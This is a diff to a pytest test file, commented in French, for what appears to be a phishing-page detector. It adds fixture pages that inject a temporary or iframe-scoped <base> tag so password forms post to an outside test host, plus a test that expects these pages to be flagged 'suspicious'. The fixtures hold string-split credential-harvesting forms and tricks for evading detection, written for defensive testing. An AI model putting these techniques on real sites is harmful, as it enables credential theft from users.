@@ -53,6 +53,10 @@ setTimeout(() => { t.textContent = "Bienvenue parmi nous"; }, 4500);</script>"""
 POPUP = b"""<!doctype html><title>Popup</title><p>Une page ordinaire, avec assez de mots.</p><script>
 const W = window.W = "<p>verify your acc" + "ount</p><fo" + "rm action='http://js.test/p'><input type='pass" + "word'></form>";
 setTimeout(() => { %s }, 1000);</script>"""
+BASED = b"""<!doctype html><title>Base</title><p>Une page ordinaire, avec assez de mots.</p><div id="h"></div><script>
+const AWAY = "http://ailleurs.test:9000/", b = document.createElement("base");
+const F = (to) => "<fo" + "rm method=post act" + "ion='" + to + "'><input type='pass" + "word'></form>";
+%s</script>"""
 PAGES = {
     "/js-popup": POPUP % b"window.open('javascript:opener.W')",
     "/js-popup-cadre": POPUP % b"""window.open("javascript:'<iframe id=f></iframe><script>setTimeout(() => { f.srcdoc = opener.W; }, 500)</scr" + "ipt>'")""",
@@ -148,6 +152,13 @@ document.getElementById("h").attachShadow({mode: "closed"}).innerHTML = "<p>veri
     "/alerte": ALERT, "/alerte-cadre": b"""<!doctype html><title>Cadre</title><p>Une page ordinaire, avec assez de mots.</p>
 <iframe src="/alerte"></iframe>""",
     # Une vraie connexion, a l'adresse complete du site.
+    # Le `<base>` de la page vaut aussi pour l'iframe qu'elle ecrit ; retire, il a deja servi.
+    "/base-cadre": BASED % b"""b.href = AWAY; document.head.append(b);
+document.body.append(document.createElement("iframe")); frames[0].document.body.innerHTML = F("/p");""",
+    "/base-bref": BASED % b"""document.getElementById("h").innerHTML = F("/p");
+setTimeout(() => { b.href = AWAY; document.head.append(b); setTimeout(() => { b.remove(); }, 400); }, 2500);""",
+    # Affiche, mais absent du HTML : une balise vide s'y ecrit sans ce qu'un script y a range.
+    "/base-dedans": BASED % b"""b.style.display = "block"; document.body.append(b); b.innerHTML = F(AWAY + "p");""",
     "/chez-soi": b"""<!doctype html><title>Connexion</title><p>Une page ordinaire, avec assez de mots.</p>
 <form id="f" method="post"><input type="password"></form><script>f.action = location.origin + "/p";</script>""",
     # Un piege, qui finit sur le site ou il envoie la saisie.
@@ -197,7 +208,7 @@ _PATHS = ("/depart", "/tardive", "/refresh", "/minuteur", "/calme", "/dl/mise-a-
           "/bref-vide", "/bref-cadre", "/bref-cadre-ombre", "/alerte", "/alerte-cadre",
           "/js-popup", "/js-popup-cadre", "/js-popup-ecrite", "/js-popup-ailleurs", "/js-popup-dessous",
           "/js-popup-texte", "/js-popup-vide", "/js-popup-longue", "/js-popup-tiers", "/js-popup-coupee",
-          "/chez-soi", "/chez-le-collecteur")
+          "/chez-soi", "/chez-le-collecteur", "/base-cadre", "/base-bref", "/base-dedans")
 
 
 @pytest.fixture(scope="module")
@@ -261,6 +272,11 @@ def test_a_form_is_external_only_when_it_leaves_the_site_that_shows_it(captures)
     at_home, trap = captures["/chez-soi"], captures["/chez-le-collecteur"]
     assert at_home["verdict"] == "benign" and any(f["action"].endswith(":9000/p") for f in at_home["dom"]["forms"])
     assert trap["verdict"] == "suspicious" and trap["dom"]["final_url"] == "http://ailleurs.test:9000/calme"
+
+
+@pytest.mark.parametrize("path", ["/base-cadre", "/base-bref", "/base-dedans"])
+def test_a_base_moves_every_form_of_its_page(captures, path):
+    assert captures[path]["verdict"] == "suspicious"
 
 
 def test_delayed_requests_are_seen(captures):
